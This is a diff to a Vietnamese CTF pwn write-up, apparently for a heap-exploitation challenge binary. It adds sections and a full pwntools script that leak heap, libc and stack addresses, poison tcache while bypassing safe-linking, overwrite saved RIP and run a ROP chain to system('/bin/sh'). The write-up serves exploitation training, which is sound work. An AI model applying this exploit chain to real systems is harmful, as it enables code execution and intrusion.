@@ -44,7 +44,7 @@ Lúc này lệnh `read()` sẽ cho phép ghi đè vượt khỏi `manufacture` t
 
 # EXPLOIT
 
-## Leak Heap
+## 1. Leak Heap
 
 Đầu tiên leak Heap bằng cách nối chuỗi đến con trỏ `description`.
 
@@ -71,7 +71,7 @@ p.recvuntil(b'\x10'*8)
 heap_leak=u64(p.recv(6)+b'\x00\x00')
 log.info('heap_leak: '+hex(heap_leak))
 ```
-## Leak libc
+## 2. Leak libc
 
 Để leak được libc thì ta cần chunk nằm trong unsorted bins và lỗ hổng Use-After-Free.
 
@@ -168,7 +168,7 @@ libc.address=libc_leak-0x21ad20
 log.info('libc.address: '+hex(libc.address))
 ```
 
-## Leak Stack
+## 3. Leak Stack
 
 Để leak được stack qua tcache bins thì có thể thực hiện theo các bước:
 
@@ -200,7 +200,7 @@ Lúc này đã có 2 chunk trong tcache bins và bug Use-After-Free. Có thể g
 
 Ta sẽ tạo ra chunk nằm ngay sau `product[8]` để ghi đè `description`.
 
-Khi edit để ghi đè fake chunk phải chú ý đến mã hóa safe-linking. Đồng thời thì ta bắt buộc phải ghi vào bins 0x100 (description) nữa nên đưa vào con trỏ hợp lệ tránh lỗi.
+Khi edit để ghi đè fake chunk phải chú ý đến mã hóa safe-linking và việc vô tình ghi đè con trỏ chunk sau của bins 0x100.
 
 - Script:
 ```py
@@ -219,11 +219,11 @@ p.sendafter(b'manufacturer:',b'B'*0x18)
 
 <img width="947" height="602" alt="Screenshot 2026-12-17 162140" src="https://github.com/user-attachments/assets/6b65fb14-ec1a-4861-b017-91026f098500" />
 
-Ta đã tiết lập được fake chunk cho tcache bins 0x50 đến nơi ta có thể ghi đè con trỏ `description`.
+Ta đã tiết lập được fake chunk cho tcache bins 0x50 đến nơi ta có thể ghi đè con trỏ `description` của `product[8]`.
 
 Và cũng tạo được 1 địa chỉ hợp lệ cho bins 0x100 để tránh bị lỗi khi `malloc()`.
 
-Bây giờ malloc 2 lần để đẩy fake chunk vào `product[9]` để ghi đè `description`.
+Bây giờ ta tạo 2 product mới để thực hiện fake chunk.
 
 - Script:
 ```py
@@ -246,9 +246,204 @@ p.sendafter(b'description:',b'A'*0x100)
 p.sendafter(b'manufacturer:',b'A'*0x8)
 ```
 
-`product[9]` bây giờ có thể ghi đè `environ` lên `description` của `product[8]`.
+`product[9]` bây giờ đã ghi đè `environ` lên `description` của `product[8]`.
 
-Bây giờ chỉ cần xuất nội dung của 
+<img width="942" height="470" alt="image" src="https://github.com/user-attachments/assets/8cf32237-d953-4716-b17b-c127df3e1cc1" />
+
+Bây giờ chỉ cần in ra nội dung để leak stack:
+
+- Script:
+```py
+p.sendlineafter(b'choice:',b'2')
+p.sendlineafter(b'Index:',str(8).encode())
+p.recvuntil(b'Description: ')
+stack_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('stack leak: '+hex(stack_leak))
+```
+
+## 4. Saved_rip overwrite
+
+<img width="943" height="957" alt="image" src="https://github.com/user-attachments/assets/ab2834ba-5457-46b9-be3b-3e52c211be9b" />
+
+Offset từ saved_rip đến stack_leak là 0x140.
+
+Bây giờ edit lại `product[9]` (fake chunk lúc nãy) để ghi đè `description` bằng saved_rip.
+
+- Script:
+```py
+saved_rip=stack_leak-0x140
+payload=b'A'*0x18
+payload+=p64(saved_rip)
+p.sendlineafter(b'choice:',b'4')
+p.sendlineafter(b'Index:',str(9).encode())
+p.sendafter(b'name:',payload)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'A'*0x8)
+```
+
+<img width="946" height="461" alt="image" src="https://github.com/user-attachments/assets/dc000dbc-2466-40a5-bf5b-94a55c0d693a" />
+
+`description` của `product[8]` đã bị đổi thành saved_rip. Bây giờ edit lại đưa ROPchain vào để thực thi system('/bin/sh').
+
+-Script:
+```py
+pop_rdi=libc.address+0x000000000002a3e5
+ret=libc.address+0x0000000000029139
+payload=p64(ret)
+payload+=p64(pop_rdi)+ p64(next(libc.search('/bin/sh')))
+payload+=p64(libc.sym['system'])
+p.sendlineafter(b'choice:',b'4')
+p.sendlineafter(b'Index:',str(8).encode())
+p.sendafter(b'name:',b'A'*0x20)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',payload)
+p.sendafter(b'manufacturer:',b'A'*0x8)
+```
+
+# RESULT
+
+<img width="1076" height="487" alt="image" src="https://github.com/user-attachments/assets/a84d4b33-58ad-42d1-b991-30167b7494b3" />
+
+# Full Script:
+
+```py
+#!/usr/bin/env python3
+from pwn import *
+context.binary=exe=ELF('./vuln_patched',checksec=False)
+libc=ELF('./libc.so.6',checksec=False)
+p=process(exe.path)
+
+#LEAK HEAP
+for i in range(9):
+    p.sendlineafter(b'choice:',b'1')
+    p.sendlineafter(b'Index:',str(i).encode())
+    p.sendafter(b'name:',str(i).encode()*0x20)
+    p.sendlineafter(b'price:',str(0x10101010).encode())
+    p.sendlineafter(b'score:',str(0x10101010).encode())
+    p.sendafter(b'description:',b'A'*0x100)
+    p.sendafter(b'manufacturer:',b'B'*0x18)
+
+p.sendlineafter(b'choice:',b'2')
+p.sendlineafter(b'Index:',str(0).encode())
+p.recvuntil(b'\x10'*8)
+heap_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('heap_leak: '+hex(heap_leak))
+
+#LEAK LIBC
+payload=b'B'*0x18
+payload+=b'\x61\x01'
+for i in range(8):
+    p.sendlineafter(b'choice:',b'4')
+    p.sendlineafter(b'Index:',str(i).encode())
+    p.sendafter(b'name:',str(i).encode()*0x20)
+    p.sendlineafter(b'price:',str(0x10101010).encode())
+    p.sendlineafter(b'score:',str(0x10101010).encode())
+    p.sendafter(b'description:',str(i).encode())
+    p.sendafter(b'manufacturer:',payload)
+
+for i in range(8):
+    p.sendlineafter(b'choice:',b'3')
+    p.sendlineafter(b'Index:',str(i).encode())
+
+for i in range(8):
+    p.sendlineafter(b'choice:',b'1')
+    p.sendlineafter(b'Index:',str(i).encode())
+    p.sendafter(b'name:',str(i).encode()*0x20)
+    p.sendlineafter(b'price:',str(0x10101010).encode())
+    p.sendlineafter(b'score:',str(0x10101010).encode())
+    p.sendafter(b'description:',str(i).encode())
+    p.sendafter(b'manufacturer:',b'B'*0x18)
+
+p.sendlineafter(b'choice:',b'2')
+p.sendlineafter(b'Index:',str(8).encode())
+p.recvuntil(b'Name: ')
+libc_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=libc_leak-0x21ad20
+log.info('libc.address: '+hex(libc.address))
+
+
+#LEAK STACK
+p.sendlineafter(b'choice:',b'1')
+p.sendlineafter(b'Index:',str(9).encode())
+p.sendafter(b'name:',b'B'*8)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'B'*0x18)
+
+p.sendlineafter(b'choice:',b'3')
+p.sendlineafter(b'Index:',str(0).encode())
+p.sendlineafter(b'choice:',b'3')
+p.sendlineafter(b'Index:',str(9).encode())
+
+pos=heap_leak+0x7f0
+pos2=heap_leak+0x1380
+xor=(heap_leak+0xac0)^(pos>>12)
+xor2=(heap_leak+0xb00)^(pos2>>12)
+p.sendlineafter(b'choice:',b'4')
+p.sendlineafter(b'Index:',str(8).encode())
+p.sendafter(b'name:',p64(xor))
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',p64(xor2))
+p.sendafter(b'manufacturer:',b'B'*0x18)
+
+
+p.sendlineafter(b'choice:',b'1')
+p.sendlineafter(b'Index:',str(0).encode())
+p.sendafter(b'name:',b'A'*0x20)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'A'*0x18)
+
+payload=b'A'*0x18
+payload+=p64(libc.sym['environ'])
+p.sendlineafter(b'choice:',b'1')
+p.sendlineafter(b'Index:',str(9).encode())
+p.sendafter(b'name:',payload)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'A'*0x8)
+
+p.sendlineafter(b'choice:',b'2')
+p.sendlineafter(b'Index:',str(8).encode())
+p.recvuntil(b'Description: ')
+stack_leak=u64(p.recv(6)+b'\x00\x00')
+log.info('stack leak: '+hex(stack_leak))
+
+# SAVED RIP OVERWRITE
+saved_rip=stack_leak-0x140
+payload=b'A'*0x18
+payload+=p64(saved_rip)
+p.sendlineafter(b'choice:',b'4')
+p.sendlineafter(b'Index:',str(9).encode())
+p.sendafter(b'name:',payload)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'A'*0x8)
+
+pop_rdi=libc.address+0x000000000002a3e5
+ret=libc.address+0x0000000000029139
+payload=p64(ret)
+payload+=p64(pop_rdi)+ p64(next(libc.search('/bin/sh')))
+payload+=p64(libc.sym['system'])
+p.sendlineafter(b'choice:',b'4')
+p.sendlineafter(b'Index:',str(8).encode())
+p.sendafter(b'name:',b'A'*0x20)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',payload)
+p.sendafter(b'manufacturer:',b'A'*0x8)
+
+p.interactive()
+```
+
 
 
 
